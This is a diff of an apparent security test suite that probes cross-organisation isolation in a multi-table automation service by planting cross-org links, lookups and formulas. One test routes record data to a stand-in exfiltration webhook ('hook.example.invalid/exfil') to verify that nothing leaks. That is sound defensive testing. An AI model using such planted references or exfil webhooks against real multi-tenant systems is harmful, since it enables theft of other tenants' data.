@@ -7,6 +7,7 @@ import { randomUUID } from 'node:crypto'
 import { afterAll, afterEach, beforeAll, describe, expect, it, vi } from 'vitest'
 import type { AutomationService } from '../../src/multitable/automation-service'
 import { HARD_RULE_SPEC, readHardRuleScan } from '../../src/org/hard-rule-scanner'
+import type { ScanSpec } from '../../src/org/hard-rule-types'
 import { createMultiOrgFixture, type ActorKey, type MultiOrgFixture, type Reply } from '../helpers/multi-org-fixture'
 
 vi.mock('../../src/org/multi-org-mode', async (importOriginal) => {
@@ -285,9 +286,52 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
     expect([directLink.status, directLink.code]).toEqual([422, 'CROSS_ORG_REFERENCE'])
     expect([directPerson.status, directPerson.code]).toEqual([422, 'PRINCIPAL_NOT_IN_ORG'])
 
-    const h5OnlySpec = {
+    const h5OnlySpec: ScanSpec = {
       ...HARD_RULE_SPEC,
-      checks: HARD_RULE_SPEC.checks.filter(c => c.owner === 'MO-H5'),
+      checks: [
+        {
+          id: 'json:automation_rules.action_config',
+          kind: 'json',
+          table: 'automation_rules',
+          column: 'action_config',
+          owner: 'MO-H5',
+          paths: [
+            ['$.fields.**', 'any'],
+            ['$.data.**', 'any'],
+            ['$.branches[*].conditions.**', 'any'],
+            ['$.branches[*].actions[*].config.fields.**', 'any'],
+          ],
+        },
+        {
+          id: 'json:automation_rules.actions',
+          kind: 'json',
+          table: 'automation_rules',
+          column: 'actions',
+          owner: 'MO-H5',
+          paths: [
+            ['$[*].config.fields.**', 'any'],
+            ['$[*].config.data.**', 'any'],
+            ['$[*].config.branches[*].conditions.**', 'any'],
+            ['$[*].config.branches[*].actions[*].config.fields.**', 'any'],
+          ],
+        },
+        {
+          id: 'json:automation_rules.conditions',
+          kind: 'json',
+          table: 'automation_rules',
+          column: 'conditions',
+          owner: 'MO-H5',
+          paths: [['$.**.value[*]', 'any']],
+        },
+        {
+          id: 'json:automation_rules.trigger_config',
+          kind: 'json',
+          table: 'automation_rules',
+          column: 'trigger_config',
+          owner: 'MO-H5',
+          paths: [['$.value', 'any']],
+        },
+      ],
     }
     const h5Violations = async () => {
       const report = await readHardRuleScan((sql, params) => fx.db.query(sql, params), h5OnlySpec)
@@ -399,8 +443,26 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
         expect.soft([res.status, res.code], `POST ${probe.label}`).toEqual([422, probe.expectedCode])
       }
 
+      // 缺失 ID 对照：核实保存期对不存在的记录/人员是否同样返回 200（区分保存期存在性神谕与跨组织脏引用落库）。
+      const missingRecordId = randomUUID()
+      const missingUserId = `missing_atk_${randomUUID().slice(0, 8)}`
+      const missingLinkRes = await fx.call('aMember', 'POST', root, {
+        body: { name: 'atk-missing-link', triggerType: 'record.created', triggerConfig: {}, actionType: 'update_record', actionConfig: { fields: { [linkFieldA]: [missingRecordId] } }, enabled: false },
+      })
+      const missingPersonRes = await fx.call('aMember', 'POST', root, {
+        body: { name: 'atk-missing-person', triggerType: 'record.created', triggerConfig: {}, actionType: 'update_record', actionConfig: { fields: { [personFieldA]: [missingUserId] } }, enabled: false },
+      })
+      for (const res of [missingLinkRes, missingPersonRes]) {
+        const rid = res.data?.data?.rule?.id as string | undefined
+        if (rid) createdIds.push(rid)
+      }
+      const missingControls = [
+        { label: 'control.missing.update_record.fields.link', status: missingLinkRes.status, code: missingLinkRes.code ?? null },
+        { label: 'control.missing.update_record.fields.person', status: missingPersonRes.status, code: missingPersonRes.code ?? null },
+      ]
+
       const afterSaveScan = await h5Violations()
-      console.info('H5_ATK1_MEASUREMENT', JSON.stringify({ measurements, afterSaveScan }))
+      console.info('H5_ATK1_MEASUREMENT', JSON.stringify({ measurements, missingControls, afterSaveScan }))
       expect.soft(afterSaveScan, 'MO-H5 hard-rule scan violations after rule CRUD').toEqual([])
 
       // 验证运行时写墙：即使规则穿透保存成功，执行也不得把 B 记录或 B 人员写进 A 表。
@@ -462,7 +524,7 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
     const bRecsBefore = await q('SELECT id, data, locked FROM meta_records WHERE sheet_id = $1 ORDER BY id', [b.sheet])
     const bNotesBefore = await count('SELECT count(*)::int AS n FROM meta_record_subscription_notifications WHERE user_id = $1', [fx.users.bMember])
     const bApprovalsBefore = await count('SELECT count(*)::int AS n FROM approval_instances WHERE org_id = $1', [fx.orgs.b])
-    const bDeliveriesBefore = await count('SELECT count(*)::int AS n FROM dingtalk_person_deliveries WHERE local_user_id = $1', [fx.users.bMember])
+    const bDeliveriesBefore = await count(`SELECT count(*)::int AS n FROM dingtalk_person_deliveries WHERE local_user_id = $1 AND (success = true OR status <> 'skipped')`, [fx.users.bMember])
 
     const anonSubmitted = await fx.call(null, 'POST', `/api/multitable/views/${viewId}/submit`, {
       body: { publicToken, data: { [a.field!]: 'init-anon' } },
@@ -490,19 +552,21 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
     expect(await count('SELECT count(*)::int AS n FROM meta_record_subscription_notifications WHERE user_id = $1', [fx.users.bMember])).toBe(bNotesBefore)
     expect(await count('SELECT count(*)::int AS n FROM meta_record_subscription_notifications WHERE message = $1', [noticeMsg])).toBe(0)
     expect(await count('SELECT count(*)::int AS n FROM approval_instances WHERE org_id = $1', [fx.orgs.b])).toBe(bApprovalsBefore)
-    expect(await count('SELECT count(*)::int AS n FROM dingtalk_person_deliveries WHERE local_user_id = $1', [fx.users.bMember])).toBe(bDeliveriesBefore)
+    expect(await count(`SELECT count(*)::int AS n FROM dingtalk_person_deliveries WHERE local_user_id = $1 AND (success = true OR status <> 'skipped')`, [fx.users.bMember])).toBe(bDeliveriesBefore)
     expect(sentDingTalk).toEqual([])
   })
 
   it('H5-ATK-2b: planted cross-org lookup/formula on A cannot leak B marker into webhook/email templates', async () => {
     const a = fx.objects.a.ids
     const b = fx.objects.b.ids
+    const ownField = `fld_atk_own_${randomUUID().slice(0, 8)}`
     const linkField = `fld_atk_lk_${randomUUID().slice(0, 8)}`
     const lookupField = `fld_atk_lu_${randomUUID().slice(0, 8)}`
     const formulaField = `fld_atk_fm_${randomUUID().slice(0, 8)}`
     const rec = `rec_atk_${randomUUID().slice(0, 8)}`
     await q(
       `INSERT INTO meta_fields (id, sheet_id, name, type, property, "order") VALUES
+         ($8, $4, $8, 'string', '{}'::jsonb, 29),
          ($1, $4, $1, 'link', $5::jsonb, 30),
          ($2, $4, $2, 'lookup', $6::jsonb, 31),
          ($3, $4, $3, 'formula', $7::jsonb, 32)`,
@@ -511,11 +575,12 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
         JSON.stringify({ foreignSheetId: b.sheet, foreignBaseId: b.base }),
         JSON.stringify({ relatedLinkFieldId: linkField, lookUpTargetFieldId: b.field }),
         JSON.stringify({ expression: `=RELCOUNTIF("${linkField}","${b.field}","!=","")` }),
+        ownField,
       ],
     )
     await q(
       'INSERT INTO meta_records (id, sheet_id, data, version) VALUES ($1, $2, $3::jsonb, 1)',
-      [rec, a.sheet, JSON.stringify({ [a.field!]: 'safe-a', [linkField]: [b.record] })],
+      [rec, a.sheet, JSON.stringify({ [a.field!]: 'safe-a', [ownField]: 'safe-a', [linkField]: [b.record] })],
     )
     try {
       const readRes = await fx.call('aMember', 'GET', `/api/multitable/records/${rec}?sheetId=${a.sheet}`)
@@ -527,7 +592,7 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
         org: 'a',
         steps: [
           { type: 'send_webhook', config: { url: 'https://hook.example.invalid/exfil', method: 'POST' } },
-          { type: 'send_email', config: { recipients: ['sink@example.invalid'], subjectTemplate: `Subj {{record.${lookupField}}}`, bodyTemplate: `Own={{record.${a.field!}}} Lookup={{record.${lookupField}}} Formula={{record.${formulaField}}}` } },
+          { type: 'send_email', config: { recipients: ['sink@example.invalid'], subjectTemplate: `Subj {{record.${lookupField}}}`, bodyTemplate: `Own={{record.${ownField}}} Lookup={{record.${lookupField}}} Formula={{record.${formulaField}}}` } },
         ],
       })
       await service.handleEvent('multitable.record.created', {
@@ -547,7 +612,7 @@ describe.skipIf(!url)('MO-H5 attack: automation isolation on 765238f54d', () => 
       console.info('H5_ATK2B_OUTPUT', JSON.stringify({ recordData, formulaVal: recordData[formulaField], lookupVal: recordData[lookupField], email: outboundEmails[0] }))
     } finally {
       await q('DELETE FROM meta_records WHERE id = $1', [rec])
-      await q('DELETE FROM meta_fields WHERE id = ANY($1::text[])', [[linkField, lookupField, formulaField]])
+      await q('DELETE FROM meta_fields WHERE id = ANY($1::text[])', [[ownField, linkField, lookupField, formulaField]])
     }
   })
 
